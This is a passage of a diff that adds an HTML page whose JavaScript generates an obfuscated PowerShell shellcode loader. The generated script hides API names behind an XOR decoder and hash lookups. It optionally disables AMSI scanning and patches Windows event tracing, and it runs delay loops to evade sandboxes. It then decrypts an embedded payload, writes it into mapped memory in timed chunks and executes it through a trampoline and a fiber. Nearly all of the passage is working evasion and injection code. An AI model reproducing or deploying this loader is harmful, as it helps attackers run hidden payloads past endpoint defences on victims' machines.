+  L.push('  $nn=$M::ReadInt32([IntPtr]($ed.ToInt64()+24))');
+  L.push('  $nr=$M::ReadInt32([IntPtr]($ed.ToInt64()+32))');
+  L.push('  $or=$M::ReadInt32([IntPtr]($ed.ToInt64()+36))');
+  L.push('  $fr=$M::ReadInt32([IntPtr]($ed.ToInt64()+28))');
+  L.push('  $ASC=[Text.Encoding]::ASCII');
+  L.push('  for($i=0;$i -lt $nn;$i++){');
+  L.push('    $pn=$M::ReadInt32([IntPtr]($b.ToInt64()+$nr+$i*4))');
+  L.push('    $nm=$M::PtrToStringAnsi([IntPtr]($b.ToInt64()+$pn))');
+  L.push('    [uint64]$h=5381');
+  L.push('    foreach($bv in $ASC.GetBytes($nm)){$h=([uint64]$h*33+[uint64]$bv) -band [uint64]4294967295}');
+  L.push('    if(([uint32]$h) -eq $th){');
+  L.push('      DBGOK "GPBH: $nm"');
+  L.push('      $od=[uint16]$M::ReadInt16([IntPtr]($b.ToInt64()+$or+$i*2))');
+  L.push('      $fn=$M::ReadInt32([IntPtr]($b.ToInt64()+$fr+$od*4))');
+  L.push('      return [IntPtr]($b.ToInt64()+$fn)}}');
+  L.push('  DBGERR "GPBH: $th not found"; return [IntPtr]::Zero}');
+
+  // NDT — $obj.(IFX([byte[]]@(...)))(args) syntax — no reflection chain, no .GetMethod/.Invoke
+  // MulticastDelegate resolved via [Type]::GetType() with IFX-decoded name
+  // v36: added SpecialName to ctor MethodAttributes; added full integer-value debug
+  L.push('function NDT{param([Type]$r,[Type[]]$p)');
+  L.push('  $an=New-Object Reflection.AssemblyName');
+  L.push('  $an.Name="a"+[guid]::NewGuid().ToString("N").Substring(0,8)');
+  // DefineDynamicAssembly — method call via decoded name, enum via EP helper
+  L.push('  $_aba=(EP ([byte[]]@('+eamba+')) ([byte[]]@('+erun+')))');
+  L.push('  DBGVAL "NDT AssemblyBuilderAccess" ([int]$_aba)');
+  L.push('  $ab=[AppDomain]::CurrentDomain.(IFX([byte[]]@('+edda+')))($an,$_aba)');
+  // DefineDynamicModule
+  L.push('  $mb=$ab.(IFX([byte[]]@('+eddm+')))((IFX([byte[]]@('+edmt+'))).Substring(0,1))');
+  // MulticastDelegate type — no string literal
+  L.push('  $mcd=[Type]::GetType((IFX([byte[]]@('+emcd+')))+","+(IFX([byte[]]@('+emscl+'))))');
+  L.push('  if($mcd -eq $null){throw "NDT: mcd null - MCD type not found"}');
+  L.push('  DBGVAL "NDT mcd" $mcd.FullName');
+  // DefineType — enum via EP
+  L.push('  $_ta=(EP ([byte[]]@('+eaota+')) ([byte[]]@('+epsa+')))');
+  L.push('  DBGVAL "NDT TypeAttributes" ([int]$_ta)');
+  L.push('  $tb=$mb.(IFX([byte[]]@('+edty+')))((IFX([byte[]]@('+edty+'))).Substring(0,1),$_ta,$mcd)');
+  L.push('  if($tb -eq $null){throw "NDT: tb null"}');
+  L.push('  DBGVAL "NDT tb.BaseType" $tb.BaseType');
+  // DefineConstructor — enums via EP
+  L.push('  $_cma=(EP ([byte[]]@('+eanma+')) ([byte[]]@('+erhp+')))');
+  L.push('  DBGVAL "NDT ctor MethodAttributes" ([int]$_cma)');
+  L.push('  $_cc=(EP ([byte[]]@('+eacca+')) ([byte[]]@('+estd+')))');
+  L.push('  DBGVAL "NDT ctor CallingConventions" ([int]$_cc)');
+  L.push('  $ct=$tb.(IFX([byte[]]@('+edct+')))($_cma,$_cc,[Type[]]@([object],[IntPtr]))');
+  // SetImplementationFlags — enum via EP
+  L.push('  $_mia=(EP ([byte[]]@('+eaimpa+')) ([byte[]]@('+ertm+')))');
+  L.push('  DBGVAL "NDT MethodImplAttributes" ([int]$_mia)');
+  L.push('  $ct.(IFX([byte[]]@('+esif+')))($_mia)');
+  // DefineMethod — enum via EP
+  L.push('  $_ima=(EP ([byte[]]@('+eanma+')) ([byte[]]@('+ephv+')))');
+  L.push('  DBGVAL "NDT Invoke MethodAttributes" ([int]$_ima)');
+  L.push('  $iv=$tb.(IFX([byte[]]@('+edmt+')))((IFX([byte[]]@('+edmt+'))).Substring(2,1),$_ima,$r,$p)');
+  L.push('  $iv.(IFX([byte[]]@('+esif+')))($_mia)');
+  // CreateType
+  L.push('  DBGVAL "NDT calling CreateType" "tb.Name=$($tb.Name) IsAbstract=$($tb.IsAbstract) IsSealed=$($tb.IsSealed)"');
+  L.push('  return $tb.(IFX([byte[]]@('+ecty+')))()}');
+
+  // GDL — Marshal.GetDelegateForFunctionPointer via $obj.(IFX(...))(args)
+  L.push('function GDL{param([IntPtr]$p,[Type]$t)');
+  L.push('  if($p -eq [IntPtr]::Zero){throw "GDL null: $($t.Name)"}');
+  L.push('  return [Runtime.InteropServices.Marshal]::(IFX([byte[]]@('+egdf+')))($p,$t)}');
+
+  // UNM — type + method names via IFX
+  L.push('DBG "UNM..."');
+  // Walk loaded assemblies - avoid full AQN which throws FileLoadException (0x80131047) in PS 5.1
+  L.push('$_sys=[AppDomain]::CurrentDomain.(IFX([byte[]]@('+egas+')))() | Where-Object {$_.(IFX([byte[]]@('+egetn+')))().(IFX([byte[]]@('+enam+'))) -eq (IFX([byte[]]@('+esys+')))} | Select-Object -First 1');
+  L.push('if(-not $_sys){throw "System asm not found"}');
+  L.push('$_ut=$_sys.(IFX([byte[]]@('+egtty+')))($(IFX([byte[]]@('+eunmt+'))));');
+  L.push('if(-not $_ut){throw "UNM not found"}');
+  L.push('function GMH{param([string]$n);$r=$_ut::(IFX([byte[]]@('+egmh+')))($n);DBGVAL "GMH($n)" ("0x"+$r.ToInt64().ToString("X16"));return $r}');
+  L.push('function GPA{param([IntPtr]$h,[string]$n);$r=$_ut::(IFX([byte[]]@('+egpa+')))([Runtime.InteropServices.HandleRef]::new($null,$h),$n);DBGVAL "GPA($n)" ("0x"+$r.ToInt64().ToString("X16"));return $r}');
+  L.push('DBGOK "UNM ready"');
+
+  // Math engine
+  L.push('$_MOD=[System.Numerics.BigInteger]::Parse("170141183460469231731687303715884105727")');
+  L.push('$_P=[System.Numerics.BigInteger]7;$_Q=[System.Numerics.BigInteger]3');
+  L.push('$_SHA=[System.Security.Cryptography.SHA256]::Create()');
+  L.push('$_ENC=[System.Text.Encoding]::UTF8');
+  L.push('function LUCAS{param([long]$idx)');
+  L.push('  $u0=[System.Numerics.BigInteger]::Zero;$u1=[System.Numerics.BigInteger]::One');
+  L.push('  for($i=2;$i -le $idx;$i++){$n=($_P*$u1-$_Q*$u0)%$_MOD;if($n -lt 0){$n+=$_MOD};$u0=$u1;$u1=$n}');
+  L.push('  if($idx -eq 0){return $u0};return $u1}');
+  L.push('function MATHPH{param([int]$iters,[string]$tag)');
+  L.push('  $sw=[System.Diagnostics.Stopwatch]::StartNew()');
+  L.push('  $st=[System.Numerics.BigInteger]31337;$ac=[System.Numerics.BigInteger]1');
+  L.push('  for($i=1;$i -le $iters;$i++){');
+  L.push('    $lc=LUCAS ($i%128)');
+  L.push('    $st=(($st*$st)+($lc*$i)+$ac)%$_MOD;if($st -lt 0){$st+=$_MOD}');
+  L.push('    $bytes=$_ENC.GetBytes("$st|$lc|$i")');
+  L.push('    $dg=[BitConverter]::ToString($_SHA.ComputeHash($bytes)).Replace("-","")');
+  L.push('    $ac=[System.Numerics.BigInteger]::Parse("0"+$dg.Substring(0,16),[Globalization.NumberStyles]::HexNumber)');
+  L.push('    $st=($st+$ac)%$_MOD}');
+  L.push('  $sw.Stop();DBGT "$tag elapsed=$($sw.Elapsed.TotalSeconds.ToString(\'F2\'))s iters=$iters"');
+  L.push('  return [int]($st -band 0xFF)}');
+
+  // Phase 1
+  L.push('DBG "=== Phase 1 ('+p1+'s / '+i1+' iters) ==="');
+  L.push('[int]$_w1=MATHPH '+i1+' "ph1";DBGVAL "ph1" $_w1');
+  L.push('$_r1=RRD;$_r2=RRD;DBGVAL "env1" "$_r1/$_r2"');
+
+  // AMSI bypass (optional)
+  if(doAmsi){
+    L.push('DBG "AMSI (struct corrupt, no VP)..."');
+    L.push('try{');
+    L.push('  $auT=[Ref].Assembly.GetType((IFX([byte[]]@('+esamsi+'))))');
+    L.push('  if($auT){');
+    L.push('    $bf=[Reflection.BindingFlags](IFX([byte[]]@('+enps+')))');
+    L.push('    $flds=$auT.GetFields($bf)');
+    L.push('    DBGVAL "au fields" $flds.Count');
+    L.push('    foreach($f in $flds){');
+    L.push('      DBGVAL "f" "$($f.Name)[$($f.FieldType.Name)]"');
+    L.push('      if($f.FieldType -eq [IntPtr] -and $f.Name -like "*ontext*"){');
+    L.push('        [IntPtr]$ctx=$f.(IFX([byte[]]@('+egv+')))($null)');
+    L.push('        DBGVAL "ctx" ("0x"+$ctx.ToInt64().ToString("X16"))');
+    L.push('        if($ctx -ne [IntPtr]::Zero){');
+    L.push('          [Runtime.InteropServices.Marshal]::(IFX([byte[]]@(0x56,0x73,0x6b,0x77,0x60,0x41,0x63,0x61,0x11,0x05)))($ctx,0)');
+    L.push('          DBGOK "amsi struct zeroed @ 0x$($ctx.ToInt64().ToString(\'X16\'))"');
+    L.push('        }else{DBGERR "ctx null"}}');
+    L.push('      if($f.FieldType -eq [bool] -and $f.Name -like "*nit*ailed*"){');
+    L.push('        $f.(IFX([byte[]]@('+esv+')))($null,$true);DBGOK "initFailed: $($f.Name)"}}');
+    L.push('  }else{DBGERR "auT null"}}catch{DBGERR "AMSI: $_"}');
+  } else {
+    L.push('DBG "AMSI: skipped (disabled)"');
+  }
+
+  // Inter-bypass gap
+  L.push('DBG "inter-bypass (7s / '+im+' iters)..."');
+  L.push('MATHPH '+im+' "inter" | Out-Null');
+  L.push('$_r3=RRD;$_r4=RRD;DBGVAL "env2" "$_r3/$_r4"');
+
+  // ETW bypass (optional)
+  if(doEtw){
+    L.push('DBG "ETW (NtProtect WCX + NtWrite)..."');
+    L.push('try{');
+    L.push('  $ntdllH=GMH (IFX([byte[]]@('+entdll+')))');
+    L.push('  if($ntdllH -ne [IntPtr]::Zero){');
+    L.push('    $eF=GPA $ntdllH (IFX([byte[]]@('+eetw+')))');
+    L.push('    if($eF -ne [IntPtr]::Zero){');
+    L.push('      $npvP=GPA $ntdllH (IFX([byte[]]@('+enpvm+')))');
+    L.push('      $npvT=NDT ([int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[uint32],[uint32].MakeByRefType())');
+    L.push('      $npv=GDL $npvP $npvT');
+    L.push('      $nwvP=GPA $ntdllH (IFX([byte[]]@('+enwvm+')))');
+    L.push('      $nwvT=NDT ([int32]) @([IntPtr],[IntPtr],[byte[]],[uint32],[uint32].MakeByRefType())');
+    L.push('      $nwv=GDL $nwvP $nwvT');
+    L.push('      $hS=[System.Diagnostics.Process]::(IFX([byte[]]@('+egcp+')))().Handle');
+    L.push('      [IntPtr]$eB=$eF;[IntPtr]$eSz=[IntPtr]::new(1);[uint32]$eO=0');
+    L.push('      [int32]$pR=$npv.(IFX([byte[]]@('+einvk+')))($hS,[ref]$eB,[ref]$eSz,[uint32]0x80,[ref]$eO)');
+    L.push('      DBGVAL "NtProtect ETW WCX" ("0x"+$pR.ToString("X8"))');
+    L.push('      [uint32]$nwr=0;[byte[]]$r1=@(0xC3)');
+    L.push('      [int32]$wR=$nwv.(IFX([byte[]]@('+einvk+')))($hS,$eF,$r1,[uint32]1,[ref]$nwr)');
+    L.push('      DBGVAL "NtWrite ETW" ("0x"+$wR.ToString("X8")+" nwr=$nwr")');
+    L.push('      [IntPtr]$eB2=$eF;[IntPtr]$eS2=[IntPtr]::new(1);[uint32]$eD=0');
+    L.push('      $npv.(IFX([byte[]]@('+einvk+')))($hS,[ref]$eB2,[ref]$eS2,$eO,[ref]$eD)|Out-Null');
+    L.push('      DBGOK "ETW patched"');
+    L.push('    }else{DBGERR "ETW fn null"}}else{DBGERR "ntdll null"}');
+    L.push('}catch{DBGERR "ETW: $_"}');
+  } else {
+    L.push('DBG "ETW: skipped (disabled)"');
+  }
+
+  L.push('$_r5=RRD;DBGVAL "env3" $_r5');
+
+  // Phase 2
+  L.push('DBG "=== Phase 2 ('+p2+'s / '+i2+' iters) ==="');
+  L.push('[int]$_w2=MATHPH '+i2+' "ph2";DBGVAL "ph2" $_w2');
+
+  // Decrypt
+  L.push('DBG "Decrypt..."');
+  L.push('$rk=[Convert]::FromBase64String(@"');
+  L.push(rkb);
+  L.push('"@)');
+  L.push('$eb2=[Convert]::FromBase64String(@"');
+  L.push(eb);
+  L.push('"@)');
+  L.push('[int]$_wa=0;[int]$_fa=1;[int]$_fb=1');
+  L.push('for($i=0;$i -lt $rk.Count;$i++){[int]$_fi=($_fa+'+p1+'*7+'+p2+'*13+'+p3+'*17+'+p4+'*23)%$rk.Count');
+  L.push('  $_wa=$_wa -bxor [int]$rk[$_fi];[int]$_ft=$_fa+$_fb;$_fa=$_fb;$_fb=$_ft');
+  L.push('  if($_fa -gt 1000000){$_fa=$_fa%997;$_fb=$_fb%997}}');
+  L.push('[int]$_sm=('+seed+' -bxor ('+seed+' -shr 8)) -band 0xFF');
+  L.push('[int]$_pm=('+p1+' -bxor ('+p2+' -shl 2) -bxor ('+p3+' -shl 4) -bxor ('+p4+' -shl 6)) -band 0xFF');
+  L.push('[int]$_wbc=($_wa -bxor $_sm -bxor $_pm) -band 0xFF');
+  L.push('DBGVAL "wb_computed" ("0x"+$_wbc.ToString("X2"));DBGVAL "wb_expected" ("'+wbH+'")');
+  L.push('if($_wbc -ne '+wbH+'){DBGERR "WHITENING MISMATCH";exit 1}else{DBGOK "Whitening OK"}');
+  L.push('$rk[0]=$rk[0] -bxor [byte]$_wbc');
+  L.push('$scc=New-Object byte[] $eb2.Length');
+  L.push('for($i=0;$i -lt $eb2.Length;$i++){$scc[$i]=$eb2[$i] -bxor $rk[$i%$rk.Length]}');
+  L.push('DBGVAL "sc[0..3]" "$($scc[0].ToString(\'X2\')) $($scc[1].ToString(\'X2\')) $($scc[2].ToString(\'X2\')) $($scc[3].ToString(\'X2\'))"');
+  L.push('DBGOK "Decrypted"');
+
+  // Phase 3
+  L.push('DBG "=== Phase 3 ('+p3+'s / '+i3+' iters) ==="');
+  L.push('[int]$_w3=MATHPH '+i3+' "ph3";DBGVAL "ph3" $_w3');
+  L.push('$_r6=RRD;$_r7=RRD;DBGVAL "env4" "$_r6/$_r7"');
+
+  // NtCreateSection + MapView
+  L.push('DBG "NtCreateSection + MapView..."');
+  L.push('$ntdll=GMH (IFX([byte[]]@('+entdll+')))');
+  L.push('if($ntdll -eq [IntPtr]::Zero){throw "ntdll null"}');
+  L.push('$ncsP=GPA $ntdll (IFX([byte[]]@('+encs+')))');
+  L.push('$ncsT=NDT ([int32]) @([IntPtr].MakeByRefType(),[uint32],[IntPtr],[IntPtr].MakeByRefType(),[uint32],[uint32],[IntPtr])');
+  L.push('$ncs=GDL $ncsP $ncsT');
+  L.push('$nmsP=GPA $ntdll (IFX([byte[]]@('+enms+')))');
+  L.push('$nmsT=NDT ([int32]) @([IntPtr],[IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr],[IntPtr],[IntPtr].MakeByRefType(),[uint32],[uint32],[uint32])');
+  L.push('$nms=GDL $nmsP $nmsT');
+  L.push('$nusP=GPA $ntdll (IFX([byte[]]@('+enus+')))');
+  L.push('$nusT=NDT ([int32]) @([IntPtr],[IntPtr])');
+  L.push('$nus=GDL $nusP $nusT');
+  L.push('[IntPtr]$secH=[IntPtr]::Zero;[IntPtr]$secSz=[IntPtr]::new('+scLen+')');
+  L.push('[int32]$ncsR=$ncs.(IFX([byte[]]@('+einvk+')))([ref]$secH,[uint32]0xF001F,[IntPtr]::Zero,[ref]$secSz,[uint32]0x40,[uint32]0x8000000,[IntPtr]::Zero)');
+  L.push('DBGVAL "NtCreateSection" ("0x"+$ncsR.ToString("X8"))');
+  L.push('if($ncsR -ne 0 -or $secH -eq [IntPtr]::Zero){throw "NCS fail: 0x$($ncsR.ToString(\'X8\'))"}');
+  L.push('DBGOK "Section: 0x$($secH.ToInt64().ToString(\'X16\'))"');
+  L.push('$hP=[System.Diagnostics.Process]::(IFX([byte[]]@('+egcp+')))().Handle');
+  L.push('[IntPtr]$rwB=[IntPtr]::Zero;[IntPtr]$rwSz=[IntPtr]::new('+scLen+')');
+  L.push('[int32]$rwR=$nms.(IFX([byte[]]@('+einvk+')))($secH,$hP,[ref]$rwB,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero,[ref]$rwSz,[uint32]2,[uint32]0,[uint32]4)');
+  L.push('DBGVAL "MapView RW" ("0x"+$rwB.ToInt64().ToString("X16")+" ret=0x"+$rwR.ToString("X8"))');
+  L.push('if($rwR -ne 0 -or $rwB -eq [IntPtr]::Zero){throw "MapView RW fail"}');
+  L.push('DBGOK "RW mapped"');
+
+  // Drip write
+  L.push('DBG "Drip-write (4KB chunks 500-1500ms)..."');
+  L.push('$chk=4096;$wr=0;$rng=New-Object System.Random');
+  L.push('$M=[Runtime.InteropServices.Marshal]');
+  L.push('while($wr -lt $scc.Length){');
+  L.push('  $cn=[Math]::Min($chk,$scc.Length-$wr)');
+  L.push('  $M::(IFX([byte[]]@('+ecopy+')))($scc,$wr,[IntPtr]($rwB.ToInt64()+$wr),$cn)');
+  L.push('  $wr+=$cn;$dl=$rng.Next(500,1500)');
+  L.push('  DBGVAL "drip" "wrote $wr/$($scc.Length) sleep=${dl}ms"');
+  L.push('  [System.Threading.Thread]::Sleep($dl)}');
+  L.push('DBGOK "Drip done"');
+
+  // Map RX view
+  L.push('[IntPtr]$rxB=[IntPtr]::Zero;[IntPtr]$rxSz=[IntPtr]::new('+scLen+')');
+  L.push('[int32]$rxR=$nms.(IFX([byte[]]@('+einvk+')))($secH,$hP,[ref]$rxB,[IntPtr]::Zero,[IntPtr]::Zero,[IntPtr]::Zero,[ref]$rxSz,[uint32]2,[uint32]0,[uint32]0x20)');
+  L.push('DBGVAL "MapView RX" ("0x"+$rxB.ToInt64().ToString("X16")+" ret=0x"+$rxR.ToString("X8"))');
+  L.push('if($rxR -ne 0 -or $rxB -eq [IntPtr]::Zero){throw "MapView RX fail"}');
+  L.push('DBGOK "RX mapped"');
+  L.push('[int32]$unR=$nus.(IFX([byte[]]@('+einvk+')))($hP,$rwB);DBGVAL "Unmap RW" ("0x"+$unR.ToString("X8"));DBGOK "RW unmapped"');
+
+  // FIC + k32
+  L.push('$k32=GMH (IFX([byte[]]@('+ek32+')))');
+  L.push('$ficP=GPA $k32 (IFX([byte[]]@('+efic+')))');
+  L.push('$ficT=NDT ([bool]) @([IntPtr],[IntPtr],[IntPtr]);$fic=GDL $ficP $ficT');
+  L.push('$fic.(IFX([byte[]]@('+einvk+')))($hP,$rxB,[IntPtr]$scc.Length)|Out-Null;DBGOK "ICache flushed"');
+
+  // Phase 4
+  L.push('DBG "=== Phase 4 ('+p4+'s / '+i4+' iters) ==="');
+  L.push('[int]$_w4=MATHPH '+i4+' "ph4";DBGVAL "ph4" $_w4');
+  L.push('$_SHA.Dispose()');
+
+  // Trampoline + fiber
+  L.push('DBG "Trampoline + fiber..."');
+  L.push('$vaP=GPA $k32 (IFX([byte[]]@('+eva+')))');
+  L.push('$vaT=NDT ([IntPtr]) @([IntPtr],[IntPtr],[uint32],[uint32]);$vaD=GDL $vaP $vaT');
+  L.push('$vpP=GPBH $k32 ([uint32]'+hVP+')');
+  L.push('$vT=NDT ([bool]) @([IntPtr],[IntPtr],[uint32],[uint32].MakeByRefType());$vpD=GDL $vpP $vT');
+  L.push('$trM=$vaD.(IFX([byte[]]@('+einvk+')))([IntPtr]::Zero,[IntPtr]::new(64),[uint32]0x3000,[uint32]0x04)');
+  L.push('if($trM -eq [IntPtr]::Zero){throw "tramp alloc fail"}');
+  L.push('DBGVAL "tramp" ("0x"+$trM.ToInt64().ToString("X16"))');
+  L.push('[byte[]]$trB=New-Object byte[] 13;$trB[0]=0x48;$trB[1]=0xB8');
+  L.push('[long]$scA=$rxB.ToInt64()');
+  L.push('$trB[2]=[byte]($scA -band 0xFF)');
+  L.push('$trB[3]=[byte](($scA -shr 8) -band 0xFF)');
+  L.push('$trB[4]=[byte](($scA -shr 16) -band 0xFF)');
+  L.push('$trB[5]=[byte](($scA -shr 24) -band 0xFF)');
+  L.push('$trB[6]=[byte](($scA -shr 32) -band 0xFF)');
+  L.push('$trB[7]=[byte](($scA -shr 40) -band 0xFF)');
+  L.push('$trB[8]=[byte](($scA -shr 48) -band 0xFF)');
+  L.push('$trB[9]=[byte](($scA -shr 56) -band 0xFF)');
+  L.push('$trB[10]=0xFF;$trB[11]=0xD0;$trB[12]=0xC3');
+  L.push('$M::(IFX([byte[]]@('+ecopy+')))($trB,0,$trM,13);$od=[uint32]0');
+  L.push('$vpD.(IFX([byte[]]@('+einvk+')))($trM,[IntPtr]::new(64),[uint32]0x20,[ref]$od)|Out-Null');
+  L.push('$fic.(IFX([byte[]]@('+einvk+')))($hP,$trM,[IntPtr]13)|Out-Null');
+  L.push('DBGOK "Trampoline -> 0x$($scA.ToString(\'X16\'))"');
+
+  // Fiber
+  L.push('$ctfP=GPBH $k32 ([uint32]'+hCTF+')');
+  L.push('if($ctfP -eq [IntPtr]::Zero){throw "CTF null"}');
+  L.push('$ctfT=NDT ([IntPtr]) @([IntPtr]);$ctfD=GDL $ctfP $ctfT');
+  L.push('$cfP=GPBH $k32 ([uint32]'+hCF+')');
+  L.push('if($cfP -eq [IntPtr]::Zero){throw "CF null"}');
+  L.push('$cfT=NDT ([IntPtr]) @([IntPtr],[IntPtr],[IntPtr]);$cfD=GDL $cfP $cfT');
+  L.push('$stfP=GPBH $k32 ([uint32]'+hSTF+')');
+  L.push('if($stfP -eq [IntPtr]::Zero){throw "STF null"}');
+  L.push('$stfT=NDT ([void]) @([IntPtr]);$stfD=GDL $stfP $stfT');
+  L.push('$mF=$ctfD.(IFX([byte[]]@('+einvk+')))([IntPtr]::Zero)');
+  L.push('DBGVAL "mainFiber" ("0x"+$mF.ToInt64().ToString("X16"))');
+  L.push('if($mF -eq [IntPtr]::Zero){throw "CTF fail"}');
+  L.push('$sF=$cfD.(IFX([byte[]]@('+einvk+')))([IntPtr]::Zero,$trM,[IntPtr]::Zero)');
+  L.push('DBGVAL "scFiber" ("0x"+$sF.ToInt64().ToString("X16"))');
+  L.push('if($sF -eq [IntPtr]::Zero){throw "CF fail"}');
+  L.push('DBGOK "SwitchToFiber..."');
+  L.push('$stfD.(IFX([byte[]]@('+einvk+')))($sF)');
+  L.push('DBGOK "Fiber returned"');
+  return L.join('\r\n');
+}
+</script>
+</body>
+</html>
